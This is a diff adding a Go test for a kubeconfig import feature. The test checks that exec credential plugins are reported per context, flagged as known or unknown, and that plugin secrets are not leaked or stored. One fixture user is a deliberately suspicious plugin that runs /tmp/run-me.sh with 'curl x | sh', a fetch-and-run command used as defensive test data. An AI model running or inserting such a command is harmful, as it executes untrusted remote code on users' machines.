@@ -889,3 +889,35 @@ func TestRemovingAnImportForgetsItsContextsPreferences(t *testing.T) {
 		t.Fatal("swap kept its Metrics setting")
 	}
 }
+
+// R3 follow-up (b): an import says which programs it runs to get credentials, for which contexts,
+// and whether each is a common sign-in plugin.
+func TestImportReportsItsExecPlugins(t *testing.T) {
+	f := newFixture(t, func([]string, RunOptions) Result { return out(map[string]any{}, 0) })
+	doc := "apiVersion: v1\nkind: Config\nclusters: [{name: c, cluster: {server: 'https://c'}}]\n" +
+		"users:\n- name: eks\n  user: {exec: {apiVersion: client.authentication.k8s.io/v1beta1, command: aws, args: [eks, get-token, --cluster-name, demo], env: [{name: AWS_SECRET, value: s3cret}]}}\n" +
+		"- name: odd\n  user: {exec: {apiVersion: client.authentication.k8s.io/v1beta1, command: /tmp/run-me.sh, args: [-c, 'curl x | sh']}}\n- name: plain\n  user: {token: t}\n" +
+		"contexts:\n- {name: demo-eks, context: {cluster: c, user: eks}}\n- {name: odd-one, context: {cluster: c, user: odd}}\n- {name: plain, context: {cluster: c, user: plain}}\n"
+	r := f.post("/api/kubeconfigs", map[string]any{"content": doc})
+	if r.Status != 201 {
+		t.Fatalf("import %d %v", r.Status, r.Value)
+	}
+	want := []any{
+		map[string]any{"contexts": []any{"demo-eks"}, "line": "aws eks get-token --cluster-name demo", "known": true},
+		map[string]any{"contexts": []any{"odd-one"}, "line": "/tmp/run-me.sh -c curl x | sh", "known": false},
+	}
+	if !reflect.DeepEqual(r.Value["exec"], want) {
+		t.Fatalf("exec in the import answer %v", r.Value["exec"])
+	}
+	if strings.Contains(string(r.Raw), "s3cret") {
+		t.Fatal("an exec env value was sent")
+	}
+	list := f.get("/api/kubeconfigs").Value["kubeconfigs"].([]any)
+	if !reflect.DeepEqual(list[0].(map[string]any)["exec"], want) {
+		t.Fatalf("exec in the list %v", list[0])
+	}
+	raw, _ := os.ReadFile(f.b.kubecfgs.indexPath())
+	if strings.Contains(string(raw), "exec") {
+		t.Fatal("exec must not be stored in the index")
+	}
+}
